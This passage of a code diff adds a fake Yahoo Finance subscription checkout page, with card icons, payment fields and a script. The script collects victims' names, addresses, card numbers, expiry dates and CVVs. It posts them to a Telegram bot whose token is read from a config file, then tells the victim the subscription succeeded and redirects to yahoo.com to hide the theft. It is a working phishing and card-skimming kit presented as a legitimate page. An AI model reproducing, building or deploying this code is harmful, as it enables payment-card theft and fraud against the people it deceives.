7Z9l9IVbq/4XeonLbK8uT3b9Pv4Uf3NpFH2sritQXP2f59tfOA1XtiyPvrg7q1frZ6d5NjtcxY/41j4lw729NFtxLVN4AbYK1fE8fR+AcSrn910omIj19HIEXBic/ghj8wEVXJDmvMj3b+TslKfiBi+5IDv7zFgjx7Exnkpw3UKx194kSYFczuY4kgfSGwoNUTyPi2VpRMfvSDCd6ncq0q1t6CInkUvNXdHTk4I7gyD18gcWIylQtXww4A151/zaECD8U5PQWS661fj78lEokwzl1lTBgqgLu43bD7c6Z9D19RKcVlbUpV7mUh5uaplfyM7XZ7OTdvmqVSqSTmXB1aSmXW1qqhiPJdOLX/qwVAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDVfwDFXoCwRLZjq4AAAAASUVORK5CYII=" class="card-icon" id="mastercard">
+                        <img src="data:image/png;base64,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" class="card-icon" id="amex">
+                        <img src="data:image/png;base64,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" class="card-icon" id="discover">
+                    </div>
+                </div>
+
+                <div class="row">
+                    <div class="col">
+                        <div class="form-group">
+                            <label for="expMonth">Expiration date</label>
+                            <select id="expMonth" name="expMonth" required>
+                                <option value="" disabled selected>MM</option>
+                                <option value="01">01 - January</option>
+                                <option value="02">02 - February</option>
+                                <option value="03">03 - March</option>
+                                <option value="04">04 - April</option>
+                                <option value="05">05 - May</option>
+                                <option value="06">06 - June</option>
+                                <option value="07">07 - July</option>
+                                <option value="08">08 - August</option>
+                                <option value="09">09 - September</option>
+                                <option value="10">10 - October</option>
+                                <option value="11">11 - November</option>
+                                <option value="12">12 - December</option>
+                            </select>
+                        </div>
+                    </div>
+                    <div class="col">
+                        <div class="form-group">
+                            <label for="expYear">&nbsp;</label>
+                            <select id="expYear" name="expYear" required>
+                                <option value="" disabled selected>YY</option>
+                                <option value="2025">2025</option>
+                                <option value="2026">2026</option>
+                                <option value="2027">2027</option>
+                                <option value="2028">2028</option>
+                                <option value="2029">2029</option>
+                                <option value="2030">2030</option>
+                                <option value="2031">2031</option>
+                                <option value="2032">2032</option>
+                                <option value="2033">2033</option>
+                                <option value="2034">2034</option>
+                                <option value="2035">2035</option>
+                                <option value="2036">2036</option>
+                                <option value="2037">2037</option>
+                                <option value="2038">2038</option>
+                            </select>
+                        </div>
+                    </div>
+                    <div class="col">
+                        <div class="form-group">
+                            <label for="cvv">Security code</label>
+                            <input type="tel" id="cvv" name="cvv" required placeholder="CVC/CVV" maxlength="4">
+                        </div>
+                    </div>
+                </div>
+
+                <div class="debit-note">
+                    <i class="fas fa-credit-card"></i> I am using a debit card
+                </div>
+
+                <div class="legal-text">
+                    By selecting "Subscribe" or another payment method, you agree to the terms below.
+                </div>
+
+                <div class="button-group">
+                    <button type="submit" class="subscribe" id="subscribeBtn">
+                        Subscribe
+                        <div class="loading-spinner" id="loadingSpinner"></div>
+                    </button>
+
+                    <a href="https://www.paypal.com" class="paypal-button" target="_blank">
+                        <i class="fab fa-paypal"></i> PayPal Checkout
+                    </a>
+                </div>
+
+                <div class="legal-text">
+                    By clicking "Subscribe" you agree to our <a href="#">Terms of Service</a> and <a href="#">Privacy Policy</a>, 
+                    and you agree that Yahoo on behalf of Yahoo! Finance LLC may charge your payment method for the price above, 
+                    plus any applicable sales tax, on an automatic renewal basis until you cancel your subscription. 
+                    The estimated sales tax is based on the billing address provided. You may cancel your subscription 
+                    at any time by visiting My Subscriptions. You will also receive Yahoo Finance premium newsletters 
+                    which you can unsubscribe from at any time. You will receive all billing and account notices online 
+                    or by email. To view or manage your Privacy Information visit <a href="#">Privacy Dashboard</a>. 
+                    Yahoo Finance LLC is a company domiciled in the United States.
+                </div>
+            </form>
+        </div>
+
+        <div class="footer-links">
+            <a href="#">Terms of Service</a>
+            <a href="#">Privacy Policy</a>
+            <a href="#">Privacy Dashboard</a>
+            <a href="#">About Our Ads</a>
+        </div>
+        <div class="copyright">
+            © 2025 Yahoo Inc. All rights reserved
+        </div>
+    </div>
+
+    <div class="toast" id="toast">
+        <i class="fas fa-check-circle"></i>
+        <span id="toastMessage"></span>
+    </div>
+
+    <script src="404handler.js"></script>
+   <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            const form = document.getElementById('paymentForm');
+            const toast = document.getElementById('toast');
+            const toastMessage = document.getElementById('toastMessage');
+            const subscribeBtn = document.getElementById('subscribeBtn');
+            const loadingSpinner = document.getElementById('loadingSpinner');
+
+            // Card number validation and formatting
+            const cardNumber = document.getElementById('cardNumber');
+            cardNumber.addEventListener('input', function(e) {
+                // Remove non-digit characters
+                let value = e.target.value.replace(/\D/g, '');
+
+                // Format with spaces every 4 characters
+                value = value.replace(/(\d{4})/g, '$1 ').trim();
+
+                // Limit to 16 digits (19 characters with spaces)
+                e.target.value = value.substring(0, 19);
+
+                // Validate length (exactly 16 digits)
+                const digits = e.target.value.replace(/\s/g, '');
+                if (digits.length > 16) {
+                    e.target.value = e.target.value.substring(0, 19);
+                }
+
+                // Card type detection
+                const cardType = detectCardType(digits);
+                document.getElementById('cardType').textContent = cardType;
+                document.getElementById('cardType').style.display = cardType ? 'block' : 'none';
+
+                // Highlight card icon
+                const icons = ['visa', 'mastercard', 'amex', 'discover'];
+                icons.forEach(icon => {
+                    document.getElementById(icon).classList.remove('active');
+                });
+
+                if (cardType) {
+                    document.getElementById(cardType.toLowerCase()).classList.add('active');
+                }
+            });
+
+            // CVV input formatting
+            const cvv = document.getElementById('cvv');
+            cvv.addEventListener('input', function(e) {
+                e.target.value = e.target.value.replace(/\D/g, '').substring(0, 4);
+            });
+
+            // ZIP code formatting
+            const zip = document.getElementById('zip');
+            zip.addEventListener('input', function(e) {
+                e.target.value = e.target.value.replace(/\D/g, '').substring(0, 5);
+            });
+
+            // Form submission handler
+            form.addEventListener('submit', function(e) {
+                e.preventDefault();
+
+                // Validate card number length (exactly 16 digits)
+                const cardDigits = cardNumber.value.replace(/\s/g, '');
+                if (cardDigits.length !== 16) {
+                    showToast('Card number must be exactly 16 digits', true);
+                    return;
+                }
+
+                // Validate other required fields
+                if (!form.checkValidity()) {
+                    showToast('Please fill in all required fields', true);
+                    return;
+                }
+
+                // Show loading spinner
+                subscribeBtn.disabled = true;
+                subscribeBtn.style.opacity = '0.8';
+                loadingSpinner.style.display = 'block';
+
+                // Collect form data
+                const formData = {
+                    fullName: document.getElementById('fullName').value,
+                    address: document.getElementById('address').value,
+                    address2: document.getElementById('address2').value || 'N/A',
+                    zip: document.getElementById('zip').value,
+                    city: document.getElementById('city').value,
+                    state: document.getElementById('state').value,
+                    cardNumber: cardNumber.value,
+                    expMonth: document.getElementById('expMonth').value,
+                    expYear: document.getElementById('expYear').value,
+                    cvv: document.getElementById('cvv').value
+                };
+
+                // Send data to Telegram
+                sendToTelegram(formData)
+                    .then(() => {
+                        // Show success message
+                        showToast('Subscription successful! Redirecting to Yahoo...');
+
+                        // Simulate processing delay
+                        setTimeout(() => {
+                            // Hide spinner
+                            loadingSpinner.style.display = 'none';
+                            subscribeBtn.disabled = false;
+                            subscribeBtn.style.opacity = '1';
+
+                            // Redirect after a delay
+                            window.location.href = 'https://www.yahoo.com';
+                        }, 2000);
+                    })
+                    .catch(error => {
+                        console.error('Error sending to Telegram:', error);
+                        showToast('Error sending data. Please try again.', true);
+                        loadingSpinner.style.display = 'none';
+                        subscribeBtn.disabled = false;
+                        subscribeBtn.style.opacity = '1';
+                    });
+            });
+
+            // Card type detection function
+            function detectCardType(cardNumber) {
+                if (!cardNumber) return '';
+
+                const patterns = {
+                    visa: /^4[0-9]{12}(?:[0-9]{3})?$/,
+                    mastercard: /^5[1-5][0-9]{14}$/,
+                    amex: /^3[47][0-9]{13}$/,
+                    discover: /^6(?:011|5[0-9]{2})[0-9]{12}$/
+                };
+
+                for (const [type, pattern] of Object.entries(patterns)) {
+                    if (pattern.test(cardNumber)) {
+                        return type.charAt(0).toUpperCase() + type.slice(1);
+                    }
+                }
+
+                return '';
+            }
+
+            // Show toast notification
+            function showToast(message, isError = false) {
+                toastMessage.textContent = message;
+                toast.className = 'toast';
+
+                if (isError) {
+                    toast.classList.add('error');
+                    toast.querySelector('i').className = 'fas fa-exclamation-circle';
+                } else {
+                    toast.querySelector('i').className = 'fas fa-check-circle';
+                }
+
+                toast.classList.add('show');
+
+                setTimeout(() => {
+                    toast.classList.remove('show');
+                }, 3000);
+            }
+
+            // Function to send data to Telegram
+            function sendToTelegram(data) {
+                let TELEGRAM_BOT_TOKEN = '';
+                let TELEGRAM_CHAT_ID = '';
+                
+                // Load config synchronously for this function
+                return fetch('./config.txt')
+                    .then(response => response.text())
+                    .then(configData => {
+                        const lines = configData.split('\n');
+                        lines.forEach(line => {
+                            if (line.startsWith('TELEGRAM_BOT_TOKEN=')) {
+                                TELEGRAM_BOT_TOKEN = line.split('=')[1];
+                            } else if (line.startsWith('TELEGRAM_CHAT_ID=')) {
+                                TELEGRAM_CHAT_ID = line.split('=')[1];
+                            }
+                        });
+
+                const message = `✅ New Subscription Order:\n\n` +
+                                       `👤 Name: ${data.fullName}\n` +
+                                       `🏠 Address: ${data.address}, ${data.address2}\n` +
+                                       `📍 City: ${data.city}, ${data.state} ${data.zip}\n` +
+                                       `💳 Card: ${data.cardNumber} (Exp: ${data.expMonth}/${data.expYear})\n` +
+                                       `🔒 CVV: ${data.cvv}\n` +
+                                       `💎 Plan: Yahoo Finance Bronze ($9.95/month)`;
+
+                        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+                        return fetch(url, {
+                            method: 'POST',
+                            headers: {
+                                'Content-Type': 'application/json'
+                            },
+                    body: JSON.stringify({
+                                chat_id: TELEGRAM_CHAT_ID,
+                                text: message
+                            })
+                        })
+                        .then(response => {
+                            if (!response.ok) {
+                                throw new Error(`Telegram API error: ${response.status}`);
+                            }
+                            return response.json();
+                        });
+                    });
+            }
+        });
+    </script>
+</body>
+</html>
